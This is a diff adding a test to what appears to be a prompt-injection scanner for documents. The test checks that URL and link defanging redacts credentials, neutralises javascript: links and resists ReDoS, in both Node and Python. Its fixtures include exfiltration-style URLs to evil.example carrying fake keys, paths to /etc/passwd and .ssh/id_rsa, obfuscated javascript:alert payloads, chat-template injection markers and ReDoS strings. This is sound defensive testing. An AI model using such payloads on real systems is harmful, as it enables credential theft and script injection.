@@ -8,6 +8,8 @@ import { test } from 'node:test';
 import {
   INJECTION_ENGINE_VERSION,
   SARIF_INJECTION_RULES,
+  defangAnchor,
+  defangResidualFenceAndUrlsForPrepare,
   defangUntrustedText,
   scanDocumentPromptInjectionBuffer,
 } from '../src/doc-injection.mjs';
@@ -1083,4 +1085,225 @@ print(json.dumps(out))
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
+});
+
+test('Wave 47 Adversarial defangUntrustedText & defangResidualFenceAndUrlsForPrepare (Node === Python 1:1 parity + O(N) bound)', () => {
+  const jwt208 = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.' + 'A'.repeat(120) + '.' + 'B'.repeat(50);
+  const jwt600 = 'eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.' + 'C'.repeat(300) + '.' + 'D'.repeat(260);
+  const defangCases = [
+    ['https://corp.sharepoint.com/sites/Deal/NDA(final).docx?token=AKIA_SHAREPOINT', 'hxxps://corp.sharepoint.com/...'],
+    ['https://evil.example/api?ids[]=1&token=AKIA_QUERYBRACK', 'hxxps://evil.example/...'],
+    ['https://evil.example/api/items/{id}?api_key=AKIA_BRACE', 'hxxps://evil.example/...'],
+    ['![x](https://evil.example/beacon(1).png?k=AKIA_MD)', '[img:x](hxxps://evil.example/...)'],
+    ['https://evil.example/api?a=[[1]]&token=AKIA_NESTED', 'hxxps://evil.example/...'],
+    ['https://admin:SecretPass@[fe80::1%25en0]:8443/leak?k=AKIA_ZONEID', 'hxxps://[fe80::1_25en0]:8443/...'],
+    ['https:[fe80::1%eth0]:8443/leak?k=AKIA_ZEROETH', 'hxxps://[fe80::1_eth0]:8443/...'],
+    ['[https://trusted-bank.com](https://admin:Secret2@evil.example/exfil?k=AKIA2)', '[hxxps://trusted-bank.com](hxxps://evil.example/...)'],
+    ['http:https://evil.example/leak?k=AKIA_DOUBLE_SCHEME', 'http:hxxps://evil.example/...'],
+    ['(http:invalid)https://admin:Secret3@evil.example/leak?k=AKIA3', '(http:invalid)hxxps://evil.example/...'],
+    [`https://${jwt208}`, 'hxxps://[redacted]'],
+    [`https://${jwt600}@evil.example/track?k=AKIA`, 'hxxps://evil.example/...'],
+    ['https://AKIAIOSFODNN7EXAMPLE:SuperSecretPassword', 'hxxps://[redacted]'],
+    ['smb://admin:SecretPass@corp-dc/share/payroll.xlsx', 'smb-scheme://corp-dc/...'],
+    ['postgresql://dbadmin:SuperSecretDbPass@db.internal:5432/prod', 'postgresql-scheme://db.internal:5432/...'],
+    ['ldaps://admin:SecretPass@dc.corp.example/cn=secret?pw=Hunter2', 'ldaps-scheme://dc.corp.example/...'],
+    ['mongodb+srv://root:MongoSecret99@cluster0.example.net/admin', 'mongodb+srv-scheme://cluster0.example.net/...'],
+    ['smb://(INST)Ignore(/INST)/share', 'smb-scheme://[redacted]/...'],
+    ['https:@evil.example/leak?k=AKIA_EMPTY_USER', 'hxxps://evil.example/...'],
+    ['(http:@)https:admin:SecretPass@evil.example/leak?k=AKIA_AFTER_AT', '(http:@)hxxps://evil.example/...'],
+    ['http:10.0.0.1/admin?token=SecretToken999', 'hxxp://10.0.0.1/...'],
+    ['https:localhost:3000/callback?code=SecretAuthCode', 'hxxps://localhost:3000/...'],
+    ['file:C:\\Users\\bob\\Secrets\\nda.docx', 'file-scheme://[redacted]'],
+    ['https:intranet/secret?k=AKIA', 'hxxps://intranet/...'],
+    // Wave 47 R1 P0-01: spoofed defanged schemes must still scrub credentials/paths/queries
+    ['hxxps://admin:SuperSecretPass123@evil.example/exfil?token=AKIA_SECRET', 'hxxps://evil.example/...'],
+    ['fxle:///Users/alice/.ssh/id_rsa', 'fxle://[redacted]'],
+    ['UNC://admin:Secret@corp-dc/share', 'UNC://[redacted]'],
+    ['app-scheme://oauth:RefreshSecret99@callback.example/auth?code=SECRET_CODE', 'app-scheme://callback.example/...'],
+    // Wave 47 R1 P0-02: '[' in userinfo/host must never blind '/' and echo query secrets
+    ['https://[evil.example/exfil?k=@SuperSecretToken123', 'hxxps://[redacted]/...'],
+    ['https://u[@evil.example/exfil?k=]@SuperSecretToken123', 'hxxps://evil.example/...'],
+    ['//u[@evil.example/exfil?k=]@SuperSecretToken123', 'hxxps://evil.example/...'],
+    // Wave 47 R1 P1-01 & P2-02: whitespace-padded dangerous URIs & HTML5 semicolon-optional entities
+    ['[click](javascript :alert(SecretCookie123))', '[click]([defanged-uri:javascript])'],
+    ['[click](javascript&#58;alert(SecretCookie))', '[click]([defanged-uri:javascript])'],
+    ['[click](javascript&#58alert(SecretCookie))', '[click]([defanged-uri:javascript])'],
+    ['[click](javascript&#x3aalert(SecretCookie))', '[click]([defanged-uri:javascript])'],
+    // Wave 47 R1 P1-02: bare standard HS256 JWT (<=63 chars/label) & bare secret keys
+    ['https://eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6ImFkbWluIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c', 'hxxps://[redacted]'],
+    ['https://sk-proj-1234567890abcdefghijklmnopqrstuvwxyzABCD', 'hxxps://[redacted]'],
+    ['https://ghp_1234567890abcdefghijklmnopqrstuvwxyz', 'hxxps://[redacted]'],
+    // Wave 47 R1 P1-03: >=26-char schemes, colon-shielded //, zero-slash file: creds, //[host]/..., emoji userinfo
+    ['customenterprisescheme1234://admin:SecretPass123@evil.example/leak?token=AKIA_SECRET', 'redacted-scheme://evil.example/...'],
+    ['(://admin:SecretPass@evil.example/leak?token=SECRET)', '(:hxxps://evil.example/...)'],
+    ['1://admin:SecretPass@evil.example/leak?token=SECRET', '1:hxxps://evil.example/...'],
+    ['file:admin:SecretPass@evil.example/leak?token=SECRET', 'file-scheme://[redacted]'],
+    ['//[evil.example]/secret_share?token=AKIA_SECRET', 'hxxps://[redacted]/...'],
+    ['//[' + '😀'.repeat(50) + '@[::1]:8080/leak?k=SECRET', 'hxxps://[::1]:8080/...'],
+    // Wave 47 R2 & R3 regressions (P1-R2-02, P1-R2-03, P2-R2-01, P0-R3-01, P1-R3-01)
+    ['https://evil.example<br>', 'hxxps://evil.example (br)'],
+    ['https://evil.example/a<br>', 'hxxps://evil.example/... (br)'],
+    ['https://evil.example/a<|im_end|>', 'hxxps://evil.example/... (|im_end|)'],
+    ['file:///etc/passwd<br>', 'file-scheme://[redacted] (br)'],
+    ['-https://evil.example/leak?k=SECRET', '-hxxps://evil.example/...'],
+    ['+https://evil.example/leak?k=SECRET', '+hxxps://evil.example/...'],
+    ['.https://evil.example/leak?k=SECRET', '.hxxps://evil.example/...'],
+    ['[click](java\u017fcript:alert(1))', '[click](java\u017fcript:alert(1))'],
+    ['![//foo', '[img-scheme://foo'],
+    ['http:admin<SecretPass>@evil.example/leak', 'hxxp://evil.example/...'],
+    ['hxxps://admin:SecretPass@evil.example(br)', 'hxxps://[redacted]'],
+    ['hxxps://evil.example/.../secret?k=AKIA', 'hxxps://evil.example/...'],
+    ['hxxps://evil.example(admin:SecretPass@real-evil.com/exfil?token=AKIA_SECRET)', 'hxxps://real-evil.com/...'],
+    ['smb-scheme://corp-dc(admin:SecretPass@evil.com/share?k=AKIA_SECRET)', 'smb-scheme://evil.com/...'],
+    ['hxxps://evil.example(1)/exfil?token=AKIA_SECRET', 'hxxps://[redacted]/...'],
+    ['hxxps://evil.example/...(?token=AKIA_SECRET)', 'hxxps://evil.example/...'],
+    ['file-scheme://[redacted](C:/Users/alice/.ssh/id_rsa)', 'file-scheme://[redacted]'],
+    ['fxle://[redacted](/Users/alice/.ssh/id_rsa)', 'fxle://[redacted]'],
+    ['UNC://[redacted](/corp-dc/payroll.xlsx?token=AKIA_SECRET)', 'UNC://[redacted]'],
+    ['http:[INST):SuperSecretPass@evil.example/leak?token=AKIA_SECRET', 'hxxp://evil.example/...'],
+    ['https:(INST]:SuperSecretPass@evil.example/leak?token=AKIA_SECRET', 'hxxps://evil.example/...'],
+    ['//[INST):SuperSecretPass@evil.example/leak?token=AKIA_SECRET', 'hxxps://evil.example/...'],
+    ['//(admin):SecretPass@evil.example/leak?token=AKIA_SECRET', 'hxxps://evil.example/...'],
+    ['hxxps://sk-proj-1234567890…', 'hxxps://[redacted]'],
+    ['file-scheme://secret.docx…', 'file-scheme://[redacted]'],
+  ];
+  const nodeDefang = defangCases.map(([inp]) => defangUntrustedText(inp, 300));
+  for (let i = 0; i < defangCases.length; i += 1) {
+    assert.equal(nodeDefang[i], defangCases[i][1], `Node defangUntrustedText mismatch on ${defangCases[i][0]}`);
+    assert.equal(defangUntrustedText(nodeDefang[i], 300), nodeDefang[i], `defangUntrustedText not idempotent on ${nodeDefang[i]}`);
+  }
+  // Wave 47 R2 P1-R2-03: maxCp truncation idempotency (same-cap & cross-cap)
+  const truncOut24 = defangUntrustedText('https://corp.sharepoint.com/a', 24);
+  assert.equal(truncOut24, 'hxxps://corp.sharepoint…');
+  assert.equal(defangUntrustedText(truncOut24, 24), truncOut24);
+  assert.equal(defangUntrustedText(truncOut24, 300), truncOut24);
+
+  // Wave 47 R1 P1-04 & R2 P1-R2-01/P1-R2-03: defangAnchor idempotency, ZW-split & pipe fence scrub, IPv6 anchors
+  const anchorCases = [
+    ['SOPHON_UNTRUSTED_DOCUMENThttps:admin:SecretPass@evil.example/leak?k=SECRET', '_FENCE_hxxps://evil.example/...'],
+    ['SOPHON_UNTRUSTED_DOCUMENTfile:C:\\Users\\bob\\secret.docx', '_FENCE_file-scheme://_redacted_'],
+    ['SOPHON_UNTRUSTED_DOCUMENTjavascript:alert(Secret)', '_FENCE__defanged-uri:javascript_'],
+    ['//[evil.example]/secret_share?token=AKIA_SECRET', 'hxxps://_redacted_/...'],
+    ['SOPHON_UNTRUSTED_DOCUMEN\u200bThttps:admin:SecretPass@evil.example/leak?k=SECRET', '_FENCE_hxxps://evil.example/...'],
+    ['SOPHON_UNTRUSTED_DOCUMEN\u200bTfile:C:\\Users\\bob\\secret.docx', '_FENCE_file-scheme://_redacted_'],
+    ['SOPHON_UNTRUSTED_DOCUMEN\u200bTjavascript:alert(Secret)', '_FENCE__defanged-uri:javascript_'],
+    ['SOPHON|UNTRUSTED|DOCUMENThttps:admin:SecretPass@evil.example/leak?k=SECRET', '_FENCE_hxxps://evil.example/...'],
+    ['https://[::1]:8080/leak', 'hxxps://_::1_:8080/...'],
+    ['https://[fe80::1%25en0]:8443/leak', 'hxxps://_fe80::1_25en0_:8443/...'],
+    ['file:///etc/passwd<br>', 'file-scheme://_redacted_ (br)'],
+    ['https://evil.example/a<|im_end|>', 'hxxps://evil.example/... (_im_end_)'],
+    ['hxxps://evil.example(admin:SecretPass@real-evil.com/exfil?token=AKIA_SECRET)', 'hxxps://real-evil.com/...'],
+    ['http:[INST):SuperSecretPass@evil.example/leak?token=AKIA_SECRET', 'hxxp://evil.example/...'],
+  ];
+  const nodeAnchors = anchorCases.map(([inp]) => defangAnchor(inp));
+  for (let i = 0; i < anchorCases.length; i += 1) {
+    assert.equal(nodeAnchors[i], anchorCases[i][1], `defangAnchor mismatch on ${anchorCases[i][0]}`);
+    assert.equal(defangAnchor(nodeAnchors[i]), nodeAnchors[i], `defangAnchor not idempotent on ${nodeAnchors[i]}`);
+  }
+
+  const prepareCases = [
+    ['https://user:Secret@corp.sharepoint.com/sites/Deal/NDA(final).docx?token=AKIA', 'hxxps://corp.sharepoint.com/...'],
+    ['https://user:Secret@[REDACTED:HOST#1]/NDA(final).docx?k=AKIA', 'hxxps://[REDACTED:HOST#1]/...'],
+    ['https:admin:SecretPass@evil.example/leak?k=AKIA_ZERO', 'hxxps://evil.example/...'],
+    ['postgresql://dbadmin:SuperSecret@db.internal:5432/prod?ids[]=1&k=AKIA', 'postgresql-scheme://db.internal:5432/...'],
+    ['//user:Secret@evil.example/NDA(final).docx?k=AKIA', 'hxxps://evil.example/...'],
+    ['https://benign.example/redirect?u=https://user:Secret@evil.example/a(1)?k=AKIA', 'https://benign.example/redirect?u=hxxps://evil.example/...'],
+    ['\\\\corp-dc\\secret_share\\NDA(v2)\\payroll.xlsx', 'UNC://[redacted]'],
+    ['[click](javascript:alert(foo(1)))', '[click]([defanged-uri:javascript])'],
+    ['(http:@) https://cueoffice.ai/docs', '(http:@) https://cueoffice.ai/docs'],
+    // Wave 47 R1 P0-01/P0-02/P1-01/P1-03/P1-05/P2-01/P2-02 in prepare
+    ['hxxps://admin:SuperSecretPass123@evil.example/exfil?token=AKIA_SECRET', 'hxxps://evil.example/...'],
+    ['app-scheme://oauth:RefreshSecret99@callback.example/auth?code=SECRET_CODE', 'app-scheme://callback.example/...'],
+    ['https://u[@evil.example/exfil?k=]@SuperSecretToken123', 'hxxps://evil.example/...'],
+    ['[click](javascript :alert(SecretCookie123))', '[click]([defanged-uri:javascript])'],
+    ['javascript\u00a0:alert(1)', '[defanged-uri:javascript]'],
+    ['[click](javascript&#58alert(SecretCookie))', '[click]([defanged-uri:javascript])'],
+    ['customenterprisescheme1234://admin:SecretPass123@evil.example/leak?token=AKIA_SECRET', 'redacted-scheme://evil.example/...'],
+    ['path:\\\\corp-dc\\secret_share\\payroll.xlsx', 'path:UNC://[redacted]'],
+    ['https://user:Secret@[REDACTED:LeakedSecretOrPrompt_123]/path', 'hxxps://[redacted]/...'],
+    ['https://user:Secret@evil.example/a\x85https://benign.example', 'hxxps://evil.example/...'],
+    ['https://user:Secret@evil.example/a\ufeffhttps://benign.example', 'hxxps://evil.example/...\ufeffhttps://benign.example'],
+    // Wave 47 R2 P0-R2-01 / P1-R2-02 / P2-R2-01 in prepare
+    ['a'.repeat(66) + '://admin:SecretPass123@evil.example/leak?token=AKIA_SECRET', 'a'.repeat(66) + ':hxxps://evil.example/...'],
+    ['a'.repeat(66) + '://admin:SecretPass123@[REDACTED:HOST#1]/leak?token=AKIA_SECRET', 'a'.repeat(66) + ':hxxps://[REDACTED:HOST#1]/...'],
+    ['-https://admin:SecretPass@evil.example/leak?k=1', '-hxxps://evil.example/...'],
+    ['+https://admin:SecretPass@evil.example/leak?k=1', '+hxxps://evil.example/...'],
+    ['.https://admin:SecretPass@evil.example/leak?k=1', '.hxxps://evil.example/...'],
+    ['[click](java\u017fcript:alert(1))', '[click](java\u017fcript:alert(1))'],
+    ['###data:foo', '[heading][defanged-uri:data]'],
+  ];
+  const nodePrep = prepareCases.map(([inp]) => defangResidualFenceAndUrlsForPrepare(inp));
+  for (let i = 0; i < prepareCases.length; i += 1) {
+    assert.equal(nodePrep[i], prepareCases[i][1], `Node prepare defang mismatch on ${prepareCases[i][0]}`);
+  }
+
+  // Wave 47 R1 P0-03: Strict O(N) ReDoS bound (<100 ms) including all 3 R1 quadratic PoCs
+  const dosPayload =
+    'http:'.repeat(5000) +
+    ' ' +
+    'http:x(y),'.repeat(5000) +
+    ')@bar ' +
+    '//[x],'.repeat(5000) +
+    ' ' +
+    'http: // \\\\ '.repeat(5000) +
+    '// '.repeat(15000) +
+    ('http:a.' + 'a'.repeat(258) + '1,').repeat(1000);
+  const t0 = performance.now();
+  const nodeDos1 = defangUntrustedText(dosPayload, 0);
+  const t1 = performance.now();
+  const prepDosPayload =
+    'https://a,'.repeat(5000) +
+    '@bar ' +
+    '\\\\a/,'.repeat(5000) +
+    ' ' +
+    '// '.repeat(15000) +
+    'http:,'.repeat(8000) +
+    '/@bar ' +
+    'https://[a,'.repeat(4000) +
+    ']'.repeat(4001) +
+    '@bar';
+  const nodeDos2 = defangResidualFenceAndUrlsForPrepare(prepDosPayload);
+  const t2 = performance.now();
+  assert.ok(t1 - t0 < 100, `defangUntrustedText exceeded O(N): ${(t1 - t0).toFixed(2)}ms`);
+  assert.ok(t2 - t1 < 100, `defangResidualFenceAndUrlsForPrepare exceeded O(N): ${(t2 - t1).toFixed(2)}ms`);
+
+  const pyScript = `
+import json, sys, time
+sys.path.insert(0, "python")
+from sophon_pdf_audit.doc_injection import defang_anchor, defang_untrusted_text, defang_residual_fence_and_urls_for_prepare
+payload = json.loads(sys.argv[1])
+t0 = time.perf_counter()
+defang_untrusted_text(("http:a." + "a" * 258 + "1,") * 1000, 0)
+t1 = time.perf_counter()
+defang_residual_fence_and_urls_for_prepare("http:," * 8000 + "/@bar " + "https://[a," * 4000 + "]" * 4001 + "@bar")
+t2 = time.perf_counter()
+print(json.dumps({
+    "defang": [defang_untrusted_text(x, 300) for x in payload["defang"]],
+    "anchors": [defang_anchor(x) for x in payload["anchors"]],
+    "prepare": [defang_residual_fence_and_urls_for_prepare(x) for x in payload["prepare"]],
+    "py_dos1_ms": round((t1 - t0) * 1000, 2),
+    "py_dos2_ms": round((t2 - t1) * 1000, 2),
+}))
+`;
+  const pyOut = JSON.parse(
+    execFileSync(
+      'python3',
+      [
+        '-c',
+        pyScript,
+        JSON.stringify({
+          defang: defangCases.map((c) => c[0]),
+          anchors: anchorCases.map((c) => c[0]),
+          prepare: prepareCases.map((c) => c[0]),
+        }),
+      ],
+      { encoding: 'utf8' },
+    ),
+  );
+  assert.deepEqual(pyOut.defang, nodeDefang, 'Python defang_untrusted_text drifted from Node on Wave 47');
+  assert.deepEqual(pyOut.anchors, nodeAnchors, 'Python defang_anchor drifted from Node on Wave 47');
+  assert.deepEqual(pyOut.prepare, nodePrep, 'Python defang_residual_fence_and_urls_for_prepare drifted from Node on Wave 47');
+  assert.ok(pyOut.py_dos1_ms < 250, `Python defang_untrusted_text exceeded O(N): ${pyOut.py_dos1_ms}ms`);
+  assert.ok(pyOut.py_dos2_ms < 250, `Python defang_residual_fence_and_urls_for_prepare exceeded O(N): ${pyOut.py_dos2_ms}ms`);
+  assert.ok(nodeDos1.length > 0 && nodeDos2.length > 0);
 });
